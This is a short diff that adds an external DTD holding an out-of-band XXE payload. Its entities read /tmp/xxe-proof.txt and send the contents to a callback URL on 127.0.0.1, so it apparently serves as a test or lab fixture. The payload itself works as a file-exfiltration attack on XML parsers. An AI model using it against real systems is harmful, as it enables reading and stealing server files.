@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///tmp/xxe-proof.txt">
+<!ENTITY % eval "<!ENTITY &#x25; send SYSTEM 'http://127.0.0.1/internal/xxe-callback.php?data=%file;'>">
+%eval;
+%send;
